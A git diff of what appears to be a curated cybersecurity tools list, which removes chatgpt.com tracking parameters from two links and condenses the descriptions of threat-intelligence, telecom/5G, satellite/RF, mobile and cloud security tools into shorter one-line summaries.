@@ -138,7 +138,7 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 - 🌐 **[IP Geolocation](https://ipgeolocation.io/)** - IP geolocation and threat intelligence API for identifying accurate IP locations, Company, ASN, VPN/proxy/Tor usage, and potential IP security signals. Ideal for OSINT, network reconnaissance, and cybersecurity investigations.
 - 🔎 **[WhoisFreaks](https://whoisfreaks.com/)** -  Comprehensive domain WHOIS, historical WHOIS, and DNS intelligence API for tracking domain ownership records, registration timelines, nameservers, and registrar details. Ideal for brand protection, threat intelligence, domain research, and cybercrime investigations.
 - 🌍 **[APIFreaks](https://apifreaks.com/)** - A robust, high-performance API hub delivering 100+ real-time APIs across 20+ categories-including IP intelligence, domain lookups, email validation, timezone data, live weather, commodity pricing, PDF generation, web screenshots, and exchange rates. Built for enterprise scalability and developer speed, ApiFreaks powers modern financial platforms, multi-currency e-commerce applications, cybersecurity solutions, and automated business workflows.
-- 🔎 [**UserSearch**](https://usersearch.com/?utm_source=chatgpt.com) - OSINT tool for searching usernames across multiple online platforms to identify public profiles, discover digital footprints, and uncover potential connections. Useful for online investigations, identity research, threat intelligence, and SOCMINT.
+- 🔎 [**UserSearch**](https://usersearch.com/) - OSINT tool for searching usernames across multiple online platforms to identify public profiles, discover digital footprints, and uncover potential connections. Useful for online investigations, identity research, threat intelligence, and SOCMINT.
 - 🌐 **[IP-Lookup.org](https://www.ip-lookup.org/)** - IP lookup and intelligence tool for checking IP geolocation, ISP, organization, ASN, hostname, IP reputation, VPN/proxy detection, Whois information, and network details.
 - 🔎 **[Osintly](https://osint.ly/?utm_source=github&utm_medium=referral&utm_campaign=hacking_tools)** - All-in-one OSINT platform combining hundreds of search modules, investigation tools, public data sources, intelligence APIs, and collaborative workspaces in a single place.
 - 🌐 **[OnionLand Search](https://onionland.live)** Onionland Search is a deep-web search engine that indexes Tor onion services.
@@ -157,7 +157,7 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 - 🌐 **[Check-Host](https://check-host.net/)** - Network monitoring and diagnostic tool for checking host availability, connectivity, ping, HTTP, TCP, and DNS from multiple locations.
 - 📊 **[Dato Capital](https://datocapital.com/)** - Business intelligence platform providing company information, corporate data, and business insights.
 - 📶 **[Kismet](https://www.kismetwireless.net/)** - Wireless network detector, sniffer, and intrusion detection.
-- 🌐 **[urlcap](https://urlcap.com/?utm_source=chatgpt.com)** - HTTP capture and analysis API for inspecting requests and responses, extracting structured web data, and detecting bots and crawlers.
+- 🌐 **[urlcap](https://urlcap.com/)** - HTTP capture and analysis API for inspecting requests and responses, extracting structured web data, and detecting bots and crawlers.
 - 🕵️ **[Maltego](https://www.maltego.com/)** - OSINT and data mining tool for information analysis.
 - 📨 **[theHarvester](https://github.com/laramies/theHarvester)** - Tool to gather emails, subdomains, hosts, and more.
 - 🕵️‍♂️ **[SpiderFoot](https://spiderfoot.tools/)** - Online OSINT service for gathering and analyzing publicly available information to discover domains, IP addresses, emails, and other digital footprints.
@@ -215,34 +215,33 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ---
 
-
 ## Threat Intelligence
 
-- 🧠 **[MISP](https://www.misp-project.org/)** - Open-source threat intelligence sharing platform used by 6,000+ organizations worldwide, supporting STIX, TAXII, OpenIOC, and automated SIEM/IDS exports.
-- 🕸️ **[OpenCTI](https://github.com/OpenCTI-Platform/opencti)** - Knowledge-graph-based CTI platform that connects indicators, actors, campaigns, and techniques in a searchable intelligence graph, with built-in STIX 2.1 and TAXII 2 support.
-- 🎯 **[IntelOwl](https://github.com/intelowlproject/IntelOwl)** - Open-source enrichment and analysis platform that automates queries across a broad range of threat intelligence sources for IOC investigation.
-- 🐉 **[Yeti](https://github.com/yeti-platform/yeti)** - CTI-DFIR investigation platform that builds richer intelligence from indicators, entities, and context, deployed via Docker with MongoDB and Redis.
-- 📡 **[ThreatBus](https://github.com/tenzir/threatbus)** - Dissemination layer that distributes threat intelligence efficiently between security systems, not a full TIP but useful as an integration layer alongside MISP or OpenCTI.
-- 🔄 **[IntelMQ](https://github.com/certtools/intelmq)** - Pipeline-based threat intelligence processing framework by CERT.at with collector, parser, expert, and output bots, using a harmonized data model covering 100+ fields.
-- 📊 **[ThreatDeck](https://github.com/ThreatDeck/ThreatDeck)** - Tracks threat intelligence feeds and surfaces meaningful changes quickly, focused on alerting on feed updates.
-- 🔍 **[AlienVault OTX](https://otx.alienvault.com/)** - Free community-driven threat intelligence platform with 100,000+ participants, offering curated IOC feeds and OpenIOC compatibility.
-- 🚨 **[ThreatFox](https://threatfox.abuse.ch/)** - Free community IOC platform by abuse.ch for searching domains, IPs, and file hashes against a constantly updated database of known malware infrastructure.
-- 🛡️ **[IBM X-Force Exchange](https://exchange.xforce.ibmcloud.com/)** - Free community threat intelligence research platform (the paid IBM SaaS upgrade was withdrawn and divested to Palo Alto Networks in 2024), offering malware reverse engineering and dark web research insights.
-- ☁️ **[Google Threat Intelligence](https://cloud.google.com/security/products/threat-intelligence)** - Combines Google’s internet-scale telemetry with Mandiant frontline research and VirusTotal community data, with agentic AI for automated detection rule creation and malware reverse engineering.
-- 🦅 **[CrowdStrike Falcon Adversary Intelligence](https://www.crowdstrike.com/products/threat-intelligence/)** - Blends machine-scale telemetry with human expertise from reverse engineers and threat collectors, offering high-fidelity reporting and production-grade connectors for SIEM/SOAR/XDR.
-- 🎯 **[Recorded Future](https://www.recordedfuture.com/)** - Broad correlated view across technical, dark web, and open source data, widely used in enterprise CTI programs for threat actor tracking and campaign analysis.
-- 🕶️ **[KELA](https://www.kela.io/)** - Specialized deep underground visibility platform monitoring criminal forums, ransomware leak sites, and botnet logs, with automated adversarial testing for GenAI tools via AiFort.
-- 🔥 **[Flare](https://flare.io/)** - Cloud-based, agentless Threat Exposure Management platform with identity-centric intelligence from dark web forums, Telegram channels, and breach repositories.
-- 📰 **[Feedly Threat Intelligence](https://feedly.com/threat-intelligence)** - AI-OSINT aggregation layer with Leo AI that reads 10,000+ curated sources, extracts IOCs structurally, tags ATT&CK techniques, and exports to Navigator, with an MCP Server for AI-assisted CTI automation.
-- 🔬 **[VirusTotal](https://www.virustotal.com/)** - Community-driven malware and IOC reputation service that serves as a data source for many TIPs and enrichment platforms.
-- 🌐 **[Shodan](https://www.shodan.io/)** - Internet-connected device search engine used for attack surface visibility and as a data source for threat intelligence enrichment.
-- 📧 **[theHarvester](https://github.com/laramies/theHarvester)** - OSINT gathering tool for emails, subdomains, hosts, and employee names, commonly used in the intelligence collection phase.
-- 🧭 **[Maltego](https://www.maltego.com/)** - Graphical link analysis tool for mapping relationships between threat actors, organizations, domains, and infrastructure using automated transforms.
-- 🕵️ **[SpiderFoot](https://github.com/smicallef/spiderfoot)** - Open-source OSINT automation with 200+ modules for gathering information on organizations, domains, IPs, and usernames, with breach detection and correlation.
-- 🔗 **[Intelligence X](https://intelx.io/)** - Search engine for leaked credentials and exposed data across deep web, dark web, Pastebin, and GitHub, continuously crawling sources traditional search engines miss.
-- 📚 **[awesome-threat-intelligence](https://github.com/hslatman/awesome-threat-intelligence)** - Curated list of threat intelligence resources, feeds, frameworks, and tools maintained by the community.
-- 🗂️ **[threat-intel (GitHub)](https://github.com/phutran1210dev/threat-intel)** - Real-time threat intelligence aggregation and visualization platform with IOC tracking, threat actor profiling, Elasticsearch/Kibana dashboards, and automated alert generation from MISP, OTX, VirusTotal, and Shodan.
-- 🌐 **[ICHI – Internet Cyber Health Index](https://ichi.global/)** - Free, source-transparent daily barometer of internet-wide cyber health. Aggregates 28+ live threat intel feeds (CISA KEV, EPSS, ransomware trackers, C2 infrastructure, DShield) into a composite hourly score for situational awareness. No signup required.
+- 🧠 **[MISP](https://www.misp-project.org/)** - Open-source threat intelligence sharing platform.
+- 🕸️ **[OpenCTI](https://github.com/OpenCTI-Platform/opencti)** - Knowledge-graph-based cyber threat intelligence platform.
+- 🎯 **[IntelOwl](https://github.com/intelowlproject/IntelOwl)** - Automated IOC enrichment and analysis platform.
+- 🐉 **[Yeti](https://github.com/yeti-platform/yeti)** - CTI and DFIR investigation platform.
+- 📡 **[ThreatBus](https://github.com/tenzir/threatbus)** - Threat intelligence sharing and integration layer.
+- 🔄 **[IntelMQ](https://github.com/certtools/intelmq)** - Automated threat intelligence collection and processing framework.
+- 📊 **[ThreatDeck](https://github.com/ThreatDeck/ThreatDeck)** - Monitors threat intelligence feeds and updates.
+- 🔍 **[AlienVault OTX](https://otx.alienvault.com/)** - Community-driven threat intelligence and IOC sharing platform.
+- 🚨 **[ThreatFox](https://threatfox.abuse.ch/)** - Community database of malicious IPs, domains, and hashes.
+- 🛡️ **[IBM X-Force Exchange](https://exchange.xforce.ibmcloud.com/)** - Threat intelligence research and malware analysis platform.
+- ☁️ **[Google Threat Intelligence](https://cloud.google.com/security/products/threat-intelligence)** - Threat intelligence powered by Google, Mandiant, and VirusTotal.
+- 🦅 **[CrowdStrike Falcon Adversary Intelligence](https://www.crowdstrike.com/products/threat-intelligence/)** - Threat actor intelligence and adversary tracking platform.
+- 🎯 **[Recorded Future](https://www.recordedfuture.com/)** - Enterprise threat intelligence and campaign analysis platform.
+- 🕶️ **[KELA](https://www.kela.io/)** - Dark web and cybercriminal intelligence platform.
+- 🔥 **[Flare](https://flare.io/)** - Threat exposure intelligence across dark web and breach sources.
+- 📰 **[Feedly Threat Intelligence](https://feedly.com/threat-intelligence)** - AI-powered intelligence collection and IOC extraction.
+- 🔬 **[VirusTotal](https://www.virustotal.com/)** - Malware analysis and IOC reputation service.
+- 🌐 **[Shodan](https://www.shodan.io/)** - Search engine for internet-connected devices and exposed services.
+- 📧 **[theHarvester](https://github.com/laramies/theHarvester)** - OSINT tool for gathering emails, domains, and hosts.
+- 🧭 **[Maltego](https://www.maltego.com/)** - Graph-based intelligence and relationship analysis tool.
+- 🕵️ **[SpiderFoot](https://github.com/smicallef/spiderfoot)** - Automated OSINT collection and infrastructure correlation tool.
+- 🔗 **[Intelligence X](https://intelx.io/)** - Search engine for leaked and exposed information.
+- 📚 **[awesome-threat-intelligence](https://github.com/hslatman/awesome-threat-intelligence)** - Curated threat intelligence tools, feeds, and resources.
+- 🗂️ **[threat-intel (GitHub)](https://github.com/phutran1210dev/threat-intel)** - Threat intelligence aggregation, visualization, and alerting platform.
+- 🌐 **[ICHI – Internet Cyber Health Index](https://ichi.global/)** - Daily internet security index aggregating live threat intelligence feeds.
 
 ---
 
@@ -273,50 +272,50 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## Telecom & 5G Security
 
-- 📡 **[FuzzyDoo](https://github.com/gabrielepongelli/FuzzyDoo)** - Open-source framework for finding flaws in the 5G landscape, enabling dynamic test message generation for encrypted communications and supporting extensible protocol integration for 5G core networks.
-- 🛡️ **[SigPloit](https://github.com/SigPloiter/SigPloit)** - Telecom signaling exploitation framework covering SS7, GTP, Diameter, and SIP protocols for testing mobile operator interconnects.
-- 🔨 **[Rodan](https://github.com/Etisalat-Egypt/Rodan)** - Telecom signaling exploitation framework by Etisalat Egypt Research Labs with SS7 and Diameter support, featuring location tracking, call/SMS interception, and fraud testing capabilities.
-- 📶 **[SWITCHSNIPER](https://github.com/detectum-cybersecurity/SWITCHSNIPER)** - Comprehensive signaling security testing framework for telecom switches and core network systems, covering SS7, GTP, Diameter, and SIP protocols across 2G through 5G networks.
-- 🧪 **[5G Houl](https://github.com/asset-group/5ghoul-5g-nr-attacks)** - Fuzzing tool that discovers vulnerabilities in 5G NR implementations, capable of misleading UEs into connecting to malicious base stations and causing connection drops or device freezes.
-- 🎯 **[RANsacked](https://dl.acm.org/doi/10.1145/3658644.3670320)** - Domain-informed fuzzing framework for LTE and 5G RAN-Core interfaces, discovering 119 vulnerabilities and 97 CVEs across ten implementations.
-- 🔬 **[CovFUZZ](https://xplorestaging.ieee.org/document/11129386)** - Coverage-based fuzzer for 4G and 5G protocols, providing automated testing for Attach procedure implementations with uplink and downlink fuzzing capabilities.
-- 🌐 **[MNSF](https://github.com/noz-co-id/MNSF)** - Mobile Network Security Framework providing open-source security testing for 2G through 5G networks using SDR and telecom stacks, with modules for SIM swap, interception, and authentication bypass testing.
-- 🔍 **[SigFW](https://github.com/P1sec/SigFW)** - Open-source signaling firewall for SS7 and Diameter filtering with anti-spoofing and anti-sniffing capabilities.
-- 📡 **[Open5GS](https://open5gs.org/)** - Open-source project for emulating 4G and 5G core network functions, widely used as a test environment for security research and fuzzing.
-- 🧑‍💻 **[UERANSIM](https://github.com/aligungr/UERANSIM)** - Open-source 5G UE and RAN simulator, commonly used for fuzzing NAS and RRC protocols in telecom security research.
-- 🔧 **[srsRAN](https://github.com/srsran/srsRAN)** - Open-source 4G and 5G software radio suite used for building man-in-the-middle fuzz models and testing cellular protocol implementations.
-- 📻 **[asnfuzzgen](https://github.com/FICS/asnfuzzgen)** - ASN.1-based fuzzing tool for Radio Resource Control protocol in 4G and 5G networks, generating syntactically correct payloads according to ASN.1 specifications.
-- 🛜 **[5Greplay](https://github.com/Montimage/5Greplay)** - NGAP fuzzing tool used for testing 5G core network AMF implementations, applied to Open5GS, free5GC, OAI, and ella-core.
-- ⚙️ **[Scapy PFCP Module](https://scapy.net/)** - Python-based packet manipulation library with PFCP module used for fuzzing 5G N4 interface communications between SMF and UPF.
-- 🖥️ **[TLS-Scanner](https://github.com/tls-attacker/TLS-Scanner)** - Open-source tool for analyzing TLS configurations in 5G core networks, checking for vulnerabilities like Padding Oracle, Bleichenbacher, POODLE, and DROWN.
-- 🔐 **[SSLyze](https://github.com/nabla-c0de/sslyze)** - Fast SSL/TLS configuration analyzer for scanning 5G core network TLS implementations, detecting CCS Injection, Heartbleed, and ROBOT vulnerabilities.
-- 🌍 **[HackRF One](https://greatscottgadgets.com/hackrf/)** - Software Defined Radio platform used with machine learning models for detecting GSM sniffing attacks and analyzing cellular communications.
-- 📡 **[USRP B210](https://www.ettus.com/all-products/ub210-kit/)** - Software Defined Radio hardware used in over-the-air baseband exploitation research and 5G security testing setups.
-- 🛰️ **[Awesome Cellular Hacking](https://github.com/W00t3k/Awesome-Cellular-Hacking)** - Curated list of cellular security research, tools, papers, and resources covering 2G through 5G, baseband hacking, IMSI catchers, and satellite-cellular integration.
+- 📡 **[FuzzyDoo](https://github.com/gabrielepongelli/FuzzyDoo)** - 5G protocol fuzzing and security testing framework.
+- 🛡️ **[SigPloit](https://github.com/SigPloiter/SigPloit)** - Signaling exploitation framework for SS7, GTP, Diameter, and SIP.
+- 🔨 **[Rodan](https://github.com/Etisalat-Egypt/Rodan)** - SS7 and Diameter security testing framework.
+- 📶 **[SWITCHSNIPER](https://github.com/detectum-cybersecurity/SWITCHSNIPER)** - Signaling security testing across 2G–5G networks.
+- 🧪 **[5G Houl](https://github.com/asset-group/5ghoul-5g-nr-attacks)** - Fuzzing tool for discovering 5G NR vulnerabilities.
+- 🎯 **[RANsacked](https://dl.acm.org/doi/10.1145/3658644.3670320)** - Domain-aware fuzzing for LTE and 5G RAN-Core interfaces.
+- 🔬 **[CovFUZZ](https://xplorestaging.ieee.org/document/11129386)** - Coverage-guided fuzzing for 4G and 5G protocols.
+- 🌐 **[MNSF](https://github.com/noz-co-id/MNSF)** - Mobile network security testing framework for 2G–5G.
+- 🔍 **[SigFW](https://github.com/P1sec/SigFW)** - SS7 and Diameter signaling firewall.
+- 📡 **[Open5GS](https://open5gs.org/)** - Open-source 4G and 5G core network implementation.
+- 🧑‍💻 **[UERANSIM](https://github.com/aligungr/UERANSIM)** - 5G UE and RAN simulator for protocol testing.
+- 🔧 **[srsRAN](https://github.com/srsran/srsRAN)** - Open-source 4G/5G software radio suite.
+- 📻 **[asnfuzzgen](https://github.com/FICS/asnfuzzgen)** - ASN.1-based RRC protocol fuzzing tool.
+- 🛜 **[5Greplay](https://github.com/Montimage/5Greplay)** - NGAP fuzzing tool for 5G core networks.
+- ⚙️ **[Scapy PFCP Module](https://scapy.net/)** - Packet manipulation and PFCP fuzzing for 5G networks.
+- 🖥️ **[TLS-Scanner](https://github.com/tls-attacker/TLS-Scanner)** - TLS security and vulnerability scanner.
+- 🔐 **[SSLyze](https://github.com/nabla-c0de/sslyze)** - SSL/TLS configuration and vulnerability analyzer.
+- 🌍 **[HackRF One](https://greatscottgadgets.com/hackrf/)** - SDR platform for cellular signal analysis and security research.
+- 📡 **[USRP B210](https://www.ettus.com/all-products/ub210-kit/)** - SDR hardware for baseband research and 5G testing.
+- 🛰️ **[Awesome Cellular Hacking](https://github.com/W00t3k/Awesome-Cellular-Hacking)** - Curated cellular security tools, research, papers, and resources.
 
 ---
 
 
 ## Satellite & RF Security
 
-- 🛰️ **[Don't Look Up](https://github.com/ssloxford/dontlookup)** - Open-source Python research tool for decoding DVB-S2 satellite data transponders, enabling evaluation of satellite IP link security and revealing unencrypted traffic on geostationary communications satellites.
-- 🔓 **[GSExtract](https://github.com/robv8foes/GSExtract)** - Python application for extracting IP traffic from DVB-S2 satellite streams, predecessor to Don't Look Up with narrower scope but foundational for satellite security research.
-- 📡 **[Universal Radio Hacker (URH)](https://github.com/jopohl/urh)** - Complete suite for wireless protocol investigation with native SDR support, offering demodulation, automatic modulation parameter detection, protocol reverse-engineering, and fuzzing components for stateless and stateful attacks.
-- 📻 **[GQRX](https://gqrx.dk/)** - Software defined radio receiver built on GNU Radio and Qt, supporting HackRF, RTL-SDR, Airspy, BladeRF, USRP and other hardware for AM/FM/SSB reception and FFT spectrum analysis.
-- 🔬 **[Inspectrum](https://github.com/miek/inspectrum)** - Offline spectrum analysis tool with spectrogram visualization, zoom and pan capabilities for examining captured RF signals including Iridium, LTE, WiFi, and satellite captures.
-- 🧰 **[GNU Radio](https://www.gnuradio.org/)** - Free and open-source signal processing framework providing blocks for modulation, demodulation, filtering, and spectrum analysis, with graphical flowgraph composition via GNU Radio Companion.
-- 📶 **[HackRF One](https://greatscottgadgets.com/hackrf/)** - Open-source Software Defined Radio platform covering 1 MHz to 6 GHz, capable of receiving and transmitting for RF security testing, satellite signal scanning, and protocol analysis.
-- 🔵 **[RTL-SDR](https://www.rtl-sdr.com/)** - Budget-friendly SDR receiver based on the RTL2832U chipset, widely used for satellite signal reception including NOAA weather satellites, amateur radio satellites, and ISS SSTV transmissions.
-- 🛰️ **[SatDump](https://github.com/SatDump/SatDump)** - Satellite image decoding software supporting a wide range of weather and Earth observation satellites for processing received RF signals into usable imagery.
-- 🖼️ **[WXtoImg](https://wxtoimgrestored.xyz/)** - NOAA weather satellite image decoding software that processes APT signals received via SDR to generate weather imagery with map overlays and ground station location configuration.
-- 📊 **[Gpredict](http://gpredict.oz9aec.net/)** - Real-time satellite tracking and orbit prediction software for identifying satellite passes over ground station locations and accounting for Doppler shift during signal reception.
-- 🎯 **[Orbitron](http://www.stoff.pl/)** - Satellite tracking software for predicting passes of NOAA, GOES, amateur radio, and other satellites, essential for planning reception windows and antenna pointing.
-- 📡 **[SatNOGS DB](https://db.satnogs.org/)** - Open database of satellite frequencies, modulations, and operational status maintained by the SatNOGS community for planning satellite signal reception.
-- 🧪 **[ESA Cybersecurity Laboratory](https://technology.esa.int/lab/cybersecurity-laboratory)** - European Space Agency facility providing end-to-end security assessment for space systems, including RF physical layer security testing, CCSDS/ECSS protocol assessment, SDLS toolkit, and hardware hacking testbeds with side-channel attack capabilities.
-- 🔐 **[SigFW](https://github.com/P1sec/SigFW)** - Open-source signaling firewall for SS7 and Diameter filtering with anti-spoofing and anti-sniffing capabilities, relevant for satellite ground segment signaling security.
-- 📻 **[TBS5927](https://www.tbsdtv.com/products/tbs5927-dvb-s2-tv-tuner-usb.html)** - USB DVB-S2 satellite receiver used with RAW data handling patches for capturing satellite transponder data for security research and IP traffic extraction.
-- 🛜 **[HackRF and RTL-SDR Satellite Scanning Guide](https://github.com/palacita135/HackRF-and-RTL-SDR-to-scan-satellite-signals)** - Step-by-step guide covering hardware selection, software setup, satellite frequency tracking, signal reception, and decoding for weather, amateur radio, and communications satellites.
-- 🎓 **[HTB SATCOM Security Essentials](https://ctf.hackthebox.com/pack/satcom-security-essentials)** - Hands-on CTF pack covering orbital mechanics, RF signal analysis, CCSDS protocols, DVB-S2 demodulation, satellite firmware reverse engineering, and ground station compromise.
+- 🛰️ **[Don't Look Up](https://github.com/ssloxford/dontlookup)** - Tool for decoding DVB-S2 satellite data and analyzing exposed traffic.
+- 🔓 **[GSExtract](https://github.com/robv8foes/GSExtract)** - Extracts IP traffic from DVB-S2 satellite streams.
+- 📡 **[Universal Radio Hacker (URH)](https://github.com/jopohl/urh)** - Wireless protocol analysis, reverse engineering, and fuzzing.
+- 📻 **[GQRX](https://gqrx.dk/)** - SDR receiver for radio monitoring and spectrum analysis.
+- 🔬 **[Inspectrum](https://github.com/miek/inspectrum)** - Visualizes and analyzes recorded RF signals.
+- 🧰 **[GNU Radio](https://www.gnuradio.org/)** - Signal processing framework for SDR applications.
+- 📶 **[HackRF One](https://greatscottgadgets.com/hackrf/)** - SDR platform for RF reception, transmission, and analysis.
+- 🔵 **[RTL-SDR](https://www.rtl-sdr.com/)** - Affordable SDR receiver for satellite and radio signal monitoring.
+- 🛰️ **[SatDump](https://github.com/SatDump/SatDump)** - Decodes satellite signals into weather and Earth observation imagery.
+- 🖼️ **[WXtoImg](https://wxtoimgrestored.xyz/)** - Decodes NOAA weather satellite images from APT signals.
+- 📊 **[Gpredict](http://gpredict.oz9aec.net/)** - Real-time satellite tracking and orbit prediction.
+- 🎯 **[Orbitron](http://www.stoff.pl/)** - Satellite tracking and pass prediction software.
+- 📡 **[SatNOGS DB](https://db.satnogs.org/)** - Community database of satellite frequencies and transmission details.
+- 🧪 **[ESA Cybersecurity Laboratory](https://technology.esa.int/lab/cybersecurity-laboratory)** - Space system security testing and protocol assessment facility.
+- 🔐 **[SigFW](https://github.com/P1sec/SigFW)** - Signaling firewall for SS7 and Diameter security.
+- 📻 **[TBS5927](https://www.tbsdtv.com/products/tbs5927-dvb-s2-tv-tuner-usb.html)** - DVB-S2 receiver for satellite signal capture and analysis.
+- 🛜 **[HackRF and RTL-SDR Satellite Scanning Guide](https://github.com/palacita135/HackRF-and-RTL-SDR-to-scan-satellite-signals)** - Guide to satellite signal reception and decoding.
+- 🎓 **[HTB SATCOM Security Essentials](https://ctf.hackthebox.com/pack/satcom-security-essentials)** - Hands-on satellite communications security training.
 
 ---
 
@@ -436,88 +435,87 @@ The [Cybersecurity Bootcamp](https://www.academy.evolvesecurity.com/cybersecurit
 
 ## Mobile Security
 
-- 🕵️ **[MobSF](https://github.com/MobSF/Mobile-Security-Framework-MobSF)** - Automated all-in-one mobile application (Android/iOS/Windows) pen-testing, malware analysis, and security assessment framework capable of static and dynamic analysis, open source under GPL-3.0.
-- 🔧 **[Frida](https://frida.re/)** - Industry-standard dynamic instrumentation toolkit for injecting scripts into native apps, enabling runtime hooking, tracing, SSL pinning bypass, and root/jailbreak detection bypass on both Android and iOS.
-- 🎯 **[Objection](https://github.com/sensepost/objection)** - Frida-powered runtime mobile exploration toolkit providing SSL pinning bypass, filesystem/keychain access, and method hooking without requiring jailbreak/root for basic operations.
-- 🔍 **[Jadx](https://github.com/skylot/jadx)** - Dex-to-Java decompiler and the current de facto standard for reading Android bytecode as readable Java source, with GUI support for code navigation.
-- 🛠️ **[Apktool](https://github.com/iBotPeaches/Apktool)** - Decompiles and rebuilds APK resources and Smali code, essential for repackaging, resource-level edits, and security patching of Android applications.
-- 🧪 **[Drozer](https://github.com/ReversecLabs/drozer)** - Leading security assessment framework for Android, specifically designed for exploiting inter-process communication (IPC) surfaces including exported activities, content providers, and broadcast receivers.
-- 🎭 **[Grapefruit](https://github.com/ChiChou/grapefruit)** - Open-source runtime mobile instrumentation toolkit powered by Frida, offering a web-based interface for inspecting, hooking, and modifying iOS and Android apps with features like Keychain access, class inspection, and privacy monitoring.
-- 🔬 **[Ghidra](https://ghidra-sre.org/)** - NSA's reverse engineering suite, particularly strong for native (.so) library analysis in Android apps and iOS Mach-O binary inspection alongside Java-layer tools.
-- 🧅 **[Androguard](https://github.com/androguard/androguard)** - Powerful reverse engineering and static analysis library for Android, integrating well with custom tooling and automation pipelines.
-- 🔐 **[FlowDroid](https://github.com/secure-software-engineering/FlowDroid)** - Precise, context/flow/field/object-sensitive taint analysis framework for Android apps, used for detecting data leakage and injection vulnerabilities.
-- 📦 **[APKLeaks](https://github.com/dwisiswant0/apkleaks)** - Scans APK files for URIs, endpoints, and hardcoded secrets, useful for quickly extracting API keys and internal URLs from compiled Android applications.
-- 🖥️ **[Corellium](https://www.corellium.com/)** - Virtualized iOS and Android device platform providing root-level access, instrumentation, and tools for mobile penetration testing, vulnerability research, and malware analysis without physical hardware.
-- 🧰 **[mobile-security-mcp](https://pypi.org/project/mobile-security-mcp/)** - MCP (Model Context Protocol) server that transforms AI agents into Android security researchers by providing automated access to apktool, jadx, Frida, Objection, and RASP bypass generation.
-- 📊 **[Nazar](https://pypi.org/project/nazar/)** - Open-source autonomous security and quality scanner supporting React Native, Flutter, and native mobile projects, with 197+ tests covering OWASP Mobile Top 10, secret detection, and store compliance.
-- 🔎 **[Pithus](https://github.com/Pithus/bazaar)** - Open-source APK analyzer with YARA rule hunting capabilities for malware detection and threat intelligence on Android applications.
-- 🛡️ **[Oversecured](https://oversecured.com/)** - Agentic offensive security platform for mobile apps with static analysis covering 175+ Android and 85+ iOS vulnerability types, providing proof of concept for each DAST finding.
-- 🏗️ **[blutter](https://github.com/worawit/blutter)** - Flutter application reverse engineering tool that extracts Dart code and function signatures from snapshot files (libapp.so) in compiled Flutter apps.
-- ⚛️ **[hermes-dec](https://github.com/P1sec/hermes-dec)** - Decompiler for Hermes bytecode (.hbc files) used in React Native apps, converting bytecode back to readable JavaScript.
+- 🕵️ **[MobSF](https://github.com/MobSF/Mobile-Security-Framework-MobSF)** - Automated mobile application security testing and malware analysis.
+- 🔧 **[Frida](https://frida.re/)** - Dynamic instrumentation toolkit for mobile app analysis and runtime hooking.
+- 🎯 **[Objection](https://github.com/sensepost/objection)** - Frida-based mobile runtime exploration and security testing.
+- 🔍 **[Jadx](https://github.com/skylot/jadx)** - Android APK and DEX decompiler.
+- 🛠️ **[Apktool](https://github.com/iBotPeaches/Apktool)** - Android APK decompilation and resource modification tool.
+- 🧪 **[Drozer](https://github.com/ReversecLabs/drozer)** - Android application security assessment framework.
+- 🎭 **[Grapefruit](https://github.com/ChiChou/grapefruit)** - GUI-based runtime instrumentation for Android and iOS.
+- 🔬 **[Ghidra](https://ghidra-sre.org/)** - Reverse engineering tool for native mobile binaries.
+- 🧅 **[Androguard](https://github.com/androguard/androguard)** - Android reverse engineering and static analysis toolkit.
+- 🔐 **[FlowDroid](https://github.com/secure-software-engineering/FlowDroid)** - Android taint analysis framework for detecting data leaks.
+- 📦 **[APKLeaks](https://github.com/dwisiswant0/apkleaks)** - Extracts URLs, endpoints, and secrets from APK files.
+- 🖥️ **[Corellium](https://www.corellium.com/)** - Virtual mobile devices for security research and penetration testing.
+- 🧰 **[mobile-security-mcp](https://pypi.org/project/mobile-security-mcp/)** - MCP server integrating tools for automated mobile security testing.
+- 📊 **[Nazar](https://pypi.org/project/nazar/)** - Mobile application security scanner for Flutter, React Native, and native apps.
+- 🔎 **[Pithus](https://github.com/Pithus/bazaar)** - Android APK analysis and malware detection platform.
+- 🛡️ **[Oversecured](https://oversecured.com/)** - Mobile application vulnerability detection and security testing platform.
+- 🏗️ **[blutter](https://github.com/worawit/blutter)** - Reverse engineering tool for compiled Flutter applications.
+- ⚛️ **[hermes-dec](https://github.com/P1sec/hermes-dec)** - Decompiler for React Native Hermes bytecode.
 
 ---
 
-
 ## Cloud Security
 
-- 🛡️ **[Prowler](https://prowler.com/)** - The world's most widely used open-source cloud security platform, automating security and compliance across AWS, Azure, GCP, Kubernetes, and SaaS providers with thousands of ready-to-use checks and AI-driven monitoring.
-- 🔍 **[ScoutSuite](https://github.com/nccgroup/ScoutSuite)** - Open-source multi-cloud security auditing tool by NCC Group that uses cloud provider APIs to gather configuration data, analyze security settings, and identify misconfigurations across AWS, Azure, GCP, Alibaba Cloud, and Oracle Cloud Infrastructure.
-- ⚙️ **[CloudSploit](https://github.com/aquasecurity/cloudsploit)** - Open-source Cloud Security Posture Management (CSPM) tool by Aqua Security that automatically detects security risks, misconfigurations, and compliance violations across multi-cloud environments with hundreds of checks aligned to CIS Benchmarks, PCI-DSS, and HIPAA.
-- 🎯 **[Pacu](https://github.com/RhinoSecurityLabs/pacu)** - Open-source AWS exploitation framework designed for offensive security testing, allowing penetration testers to exploit configuration flaws within AWS accounts using modular attack modules including privilege escalation, IAM backdooring, and Lambda attacks.
-- 🧪 **[CloudGoat](https://github.com/RhinoSecurityLabs/cloudgoat)** - Rhino Security Labs' "Vulnerable by Design" cloud deployment tool providing CTF-style scenarios in AWS and Azure for exploring environments, identifying vulnerabilities, and practicing exploitation in a safe training context.
-- 🧮 **[Steampipe](https://steampipe.io/)** - Zero-ETL tool for querying cloud APIs and services using SQL, with 2000+ tables across AWS, Azure, GCP, Kubernetes, GitHub, and 100+ other plugins for real-time cloud data access and compliance scanning.
-- 📦 **[Checkov](https://www.checkov.io/)** - Static code analysis tool for scanning Infrastructure as Code (IaC) files for misconfigurations, with 750+ predefined policies covering Terraform, CloudFormation, Kubernetes, Docker, and Helm charts, plus CIS and AWS Foundations Benchmark compliance.
-- 🔐 **[Cloudsplaining](https://cloudsplaining.readthedocs.io/)** - AWS IAM security assessment tool that identifies violations of least privilege in IAM policies and generates HTML reports, detecting risks including data exfiltration, infrastructure modification, resource exposure, and privilege escalation.
